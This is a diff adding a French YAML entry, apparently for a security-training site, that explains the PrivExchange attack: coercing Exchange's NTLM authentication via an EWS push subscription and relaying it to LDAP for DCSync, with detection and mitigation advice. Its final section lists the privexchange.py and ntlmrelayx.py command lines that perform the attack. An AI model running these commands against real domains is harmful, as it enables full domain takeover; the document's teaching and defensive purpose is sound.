@@ -1,0 +1,38 @@
+nom: PrivExchange
+accroche: >
+  Exchange permet à un utilisateur de s'abonner à des notifications « push » vers une URL de son
+  choix. Le serveur Exchange va frapper cette URL et s'y authentifier, régulièrement, avec son
+  compte machine — Tier 0.
+diagramme:
+  titre: PrivExchange — Exchange s'authentifie pour nous
+  description: >
+    Séquence d'une attaque PrivExchange : l'attaquant s'abonne à des notifications push EWS avec
+    une URL de rappel chez lui, Exchange s'authentifie en NTLM chez l'attaquant de façon répétée,
+    et la négociation est relayée vers LDAP pour obtenir le DCSync.
+  acteurs:
+    - {id: A, nom: Attaquant, sous: "URL de rappel", tag: OPS, type: input}
+    - {id: EXCH, nom: Exchange, sous: "EWS · push", tag: CIBLE, type: cible}
+    - {id: DC, nom: "Contrôleur AD", sous: "LDAP", tag: KDC, type: backend}
+  légende:
+    butin: "NTLM d'Exchange"
+  etapes:
+    - {etape: 1, de: A, a: EXCH, message: "EWS · ABONNEMENT PUSH", type: http, encart: "l'URL de rappel pointe chez nous", note: "abonnement EWS push : Exchange notifiera l'URL choisie par l'attaquant"}
+    - {etape: 2, de: EXCH, a: A, message: AUTHENTIFICATION NTLM, type: butin, encart: "répété, tant que l'abonnement existe", note: "Exchange s'authentifie en NTLM vers l'URL de rappel, avec son compte machine"}
+    - {etape: 3, de: A, a: DC, message: "RELAIS · LDAP", note: "relais vers LDAP : les droits de réplication d'Exchange donnent le DCSync"}
+sections:
+  - titre: Pourquoi ça marche
+    texte: >
+      Le serveur fait la requête à la place de l'utilisateur, avec son propre compte — qui possède
+      les droits de réplication du domaine.
+    points:
+      - "**Prérequis** : une boîte aux lettres. Exchange doit être présent."
+      - "**Butin** : l'authentification NTLM du serveur Exchange — et par relais LDAP, le DCSync."
+      - "Correctif de 2019 : l'URL de rappel est désormais validée. Les parcs patchés en sont à l'abri — mais l'architecture (Exchange Tier 0) reste."
+  - titre: Comment le détecter
+    points:
+      - "**4776** pour le compte machine d'Exchange depuis un hôte inhabituel ; abonnements EWS push inattendus."
+      - "**Parade** : patch, signature LDAP, retirer les droits de réplication aux serveurs Exchange."
+  - titre: Outils
+    points:
+      - "`privexchange.py -h exchange.domaine.lab -d domaine.lab -u utilisateur -ah hôte-attaquant`"
+      - "`ntlmrelayx.py -t ldap://dc.domaine.lab --escalate-user utilisateur`"
